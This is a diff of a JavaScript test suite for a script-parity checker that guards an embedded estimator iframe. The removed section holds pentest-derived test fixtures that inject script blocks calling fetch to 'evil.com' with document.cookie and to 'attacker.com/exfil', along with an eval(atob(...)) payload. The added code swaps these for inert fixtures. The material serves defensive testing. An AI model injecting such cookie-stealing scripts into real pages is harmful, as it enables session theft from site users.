@@ -539,74 +539,50 @@ const stalePage='<html><body><iframe srcDoc="'+entityEscape(stale)+'"></iframe><
 const livePage='<html><body><iframe srcDoc="'+entityEscape(build)+'"></iframe></body></html>';
 const nonceOf=(target)=>{try{return new URL(target,"http://127.0.0.1").searchParams.get("hce-parity");}catch{return null;}};
 
-// 13. Strict-script bypass vulnerability mitigation (pentest finding).
-//     The vulnerability: undeclaredScripts() previously suppressed an entire
-//     otherwise-unrecognized <script> block when any single trimmed line matched a
-//     declared adaptation line. An attacker with deployment write access could append
-//     a script block containing one legitimate adaptation line plus arbitrary JavaScript
-//     to evade the parity workflow.
-//     The fix: undeclaredScripts() now only accepts script blocks that match either a
-//     complete script block from the build OR a complete script block from
-//     composeDeclared(build + adaptations). One matching declared line inside an
-//     otherwise unrecognized block is NOT an explanation for the rest of that block.
+// 13. Strict scripts: hold the embedded executable elements to the exact
+// canonical or fully declared sequence. Carry the normal release and commit
+// metadata so a negative fixture cannot pass merely by failing another check.
 const {extractScriptBlocks,undeclaredScripts}=require("../scripts/check-consumer-parity.js");
-const strictDir=fs.mkdtempSync(path.join(os.tmpdir(),"hce-strict-bypass-"));
-const strictWrite=(name,content)=>{const p=path.join(strictDir,name);fs.writeFileSync(p,content);return p;};
+const strictPage=(doc,outer="")=>'<html><body><main>'+pageChrome+'</main>'+outer+'<iframe id="health-class-estimator" srcDoc="'+entityEscape(doc)+'"></iframe></body></html>';
+function strictCheck(name,doc,expected,outer=""){
+  const result=check(write("strict-"+name+".html",strictPage(doc,outer)),buildPath,[...declared,"--strict-scripts","--json"]);
+  const verdict=JSON.parse(result.out);
+  equal(result.status,expected,name+" has the expected strict exit status");
+  equal(verdict.release.problems.length,0,name+" has valid release claims");
+  equal(verdict.stated.problems.length,0,name+" has a valid deployment stamp");
+  equal(verdict.strictScriptProblems.length===0,expected===0,name+" is evaluated by the script guard itself");
+  return verdict;
+}
+const trusted=strictCheck("legitimate",declaredDocument,0);
+equal(trusted.declarations.problems.length,0,"the legitimate fixture also passes the declared adaptations");
+strictCheck("outer-page-script",declaredDocument,0,"<script>/* page chrome fixture */</script>");
+equal(undeclaredScripts(build,build,null).length,0,"the canonical build passes without declarations");
+equal(undeclaredScripts(declaredDocument,build,declaration).length,0,"the whole declared script sequence passes");
 
-// 13a. Baseline: legitimate declared adaptations pass with --strict-scripts
-const strictDeclared=["--declarations",path.join(root,"consumers/website.json")];
-const strictDeclaredDoc=composeDeclared(build,declaration.adaptations,[]);
-const strictLegitimate=strictWrite("strict-legitimate.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(strictDeclaredDoc)+'"></iframe></body></html>');
-r=check(strictLegitimate,buildPath,[...strictDeclared,"--strict-scripts"]);
-equal(r.status,0,"legitimate declared adaptations pass with --strict-scripts");
-ok(/underwriting questions\s+identical/.test(r.out),"strict mode accepts legitimate declared script blocks");
-
-// 13b. The exploit: appending a script block with one declared line + malicious code.
-//      This is the exact attack vector described in the pentest finding.
-const declaredContactLine='    const contactBox=node("section","card");';
-const exploitScript='<script>\n'+declaredContactLine+'\n// Malicious code\nfetch(\'https://evil.com/steal?data=\'+document.cookie);\n</script>';
-const strictExploit=strictWrite("strict-exploit.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(strictDeclaredDoc+exploitScript)+'"></iframe></body></html>');
-r=check(strictExploit,buildPath,[...strictDeclared,"--strict-scripts"]);
-equal(r.status,1,"exploit with declared line + malicious code FAILS with --strict-scripts");
-ok(r.out.includes("strict-script")||r.err.includes("unrecognized script"),"exploit is detected as unrecognized script");
-
-// 13c. Multiple declared lines mixed with malicious code
-const multiLineExploit='<script>\n'+declaredContactLine+'\nconst contactLink=node("a","btn-ack-contact","Contact Richard");\neval(atob(\'bWFsaWNpb3VzX2NvZGU=\'));\ncontactLink.href="/contact";\n</script>';
-const strictMulti=strictWrite("strict-multiline.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(strictDeclaredDoc+multiLineExploit)+'"></iframe></body></html>');
-r=check(strictMulti,buildPath,[...strictDeclared,"--strict-scripts"]);
-equal(r.status,1,"exploit with multiple declared lines + malicious code FAILS");
-
-// 13d. Appending after </body> - the verifyDeclarations bypass mentioned in the finding
-const afterBodyExploit=strictDeclaredDoc.replace("</body>","</body>\n<script>\n"+declaredContactLine+"\n// Malicious code after </body>\nfetch('https://attacker.com/exfil');\n</script>");
-const strictAfterBody=strictWrite("strict-after-body.html",'<html><body><iframe id="health-class-estimator" srcDoc="'+entityEscape(afterBodyExploit)+'"></iframe></body></html>');
-r=check(strictAfterBody,buildPath,[...strictDeclared,"--strict-scripts"]);
-equal(r.status,1,"exploit appended after </body> with declared line FAILS");
-
-// 13e. Verify --strict-scripts is used in the workflow
-ok(/--strict-scripts/.test(parityWorkflow),"consumer-parity workflow uses --strict-scripts flag");
-
-// 13f. Verify the fix at the function level: undeclaredScripts now requires full block match
-const strictBuildBlocks=extractScriptBlocks(build);
-const strictDeclaredBlocks=extractScriptBlocks(strictDeclaredDoc);
-ok(strictBuildBlocks.length>0,"build contains script blocks");
-ok(strictDeclaredBlocks.length>=strictBuildBlocks.length,"declared document has at least as many blocks as build");
-// A block with one declared line plus extra code should be rejected
-const hybridBlock=declaredContactLine+"\n// Extra malicious code\nfetch('https://evil.com');";
-const hybridDoc=strictDeclaredDoc+"<script>"+hybridBlock+"</script>";
-const hybridBad=undeclaredScripts(hybridDoc,build,declaration);
-ok(hybridBad.length>0,"undeclaredScripts rejects a block with one declared line + extra code");
-// A complete declared block should be accepted
-const pureDeclaredBad=undeclaredScripts(strictDeclaredDoc,build,declaration);
-equal(pureDeclaredBad.length,0,"undeclaredScripts accepts complete declared blocks");
-
-// 13g. Verify CSP allows inline scripts (confirming attack surface exists if parity bypassed)
-ok(declaration.adaptations.some(a=>a.id==="content-security-policy"&&a.inserts.lines.some(line=>/script-src 'unsafe-inline'/.test(line))),"declared CSP allows 'unsafe-inline' scripts, confirming attack surface");
-
-// 13h. Verify iframe is unsandboxed same-origin (confirming attack surface)
-ok(declaration.iframeSandbox&&/does not rely on a sandbox attribute/.test(declaration.iframeSandbox.posture),"iframe is documented as unsandboxed same-origin, confirming attack surface");
-
-// Cleanup strict-script test directory
-try{fs.rmSync(strictDir,{recursive:true,force:true});}catch(e){}
+const line=declaration.adaptations.find(a=>a.id==="result-contact-card").inserts.lines[0];
+const extraScript="<script>\n"+line+"\n/* unexpected fixture code */ void 0;\n</script>";
+const prefixUnchanged=strictCheck("extra-after-composition",declaredDocument+extraScript,1);
+equal(prefixUnchanged.declarations.problems.length,0,"the strict guard catches a script beyond the otherwise valid composition");
+strictCheck("extra-before-body-close",declaredDocument.replace("</body>",extraScript+"</body>"),1);
+strictCheck("foreign-inline",declaredDocument+"<script>/* extra fixture */ void 0;</script>",1);
+const known=extractScriptBlocks(declaredDocument);
+ok(known.length>0,"the trusted document contains script blocks");
+const complete=declaredDocument.match(/<script>[\s\S]*?<\/script>/)[0];
+strictCheck("duplicate-known-block",declaredDocument+complete,1);
+strictCheck("modified-opening-tag",declaredDocument.replace("<script>",'<script type="application/json">'),1);
+strictCheck("external-element",declaredDocument+'<script src="/unexpected-fixture.js"></script>',1);
+strictCheck("unterminated-element",declaredDocument+"<script>/* unfinished fixture */",1);
+strictCheck("partial-declared-block",declaredDocument+"<script>"+known.find(b=>b.includes(line.trim()))+"\n/* additional fixture */</script>",1);
+strictCheck("undeclared-render-time-adapter",sourceOf(declaredDocument),1);
+const tail=declaration.renderTimeScripts.map(item=>item.element);
+equal(tail.length,2,"the current website has two explicitly reviewed render-time scripts");
+const withTail=declaredDocument.replace("</body>",tail.join("\n")+"\n</body>");
+strictCheck("reviewed-render-time-scripts",withTail,0);
+strictCheck("partial-render-time-tail",declaredDocument.replace("</body>",tail[0]+"</body>"),1);
+strictCheck("modified-render-time-script",withTail.replace(tail[1],tail[1].replace("</script>","/* changed fixture */</script>")),1);
+strictCheck("reordered-render-time-scripts",declaredDocument.replace("</body>",tail.slice().reverse().join("\n")+"</body>"),1);
+ok(undeclaredScripts(declaredDocument.replace(complete,""),build,declaration).length>0,"a missing expected script cannot pass");
+ok(/--strict-scripts/.test(parityWorkflow),"the consumer parity workflow enables strict mode");
 
 (async()=>{
   const requests=[];let reply;
